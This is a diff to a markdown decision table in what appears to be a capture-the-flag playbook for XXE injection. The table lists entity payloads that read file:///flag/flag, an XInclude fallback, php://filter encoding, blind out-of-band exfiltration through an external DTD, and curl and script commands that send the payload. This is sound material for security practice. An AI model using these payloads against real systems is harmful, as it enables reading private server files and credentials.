@@ -41,8 +41,8 @@ Note: [xxe](../05-injection/xxe.md). Find a field whose value is **shown back** 
 | Send | You see | Go |
 |---|---|---|
 | `<!DOCTYPE x [<!ENTITY e "PROBE">]>` + `<title>&e;</title>` | `PROBE` shown | entities on → next row |
-| `<!ENTITY e SYSTEM "file:///flag/flag">` | flag | done (inj4): `python scripts/injection/xxe_send.py $T/import --file /flag/flag` |
-| "DOCTYPE not allowed" | DTDs off | not XXE; other input |
+| `<!ENTITY e SYSTEM "file:///flag/flag">` | flag | done (inj4): `python scripts/injection/xxe_send.py $T/import --file /flag/flag`, or curl: `curl -s $T/import -H 'Content-Type: application/xml' --data-binary @xxe.xml` (or Burp Repeater) |
+| "DOCTYPE not allowed" | DTDs off | try XInclude in one element (`<xi:include parse="text" href="file:///flag/flag"/>`, [xxe §2](../05-injection/xxe.md#2-variants)); nothing → other input |
 | entity works but file has `<` `&` (breaks XML) | | `php://filter/convert.base64-encode/resource=…` (PHP) or CDATA via external DTD |
 | nothing reflected | blind | external DTD on your server → OOB ([xxe §2](../05-injection/xxe.md#2-variants)) |
 | no XML field but upload accepts SVG/DOCX/XLSX | XML in disguise | [xxe §3](../05-injection/xxe.md#3-xml-in-disguise) |
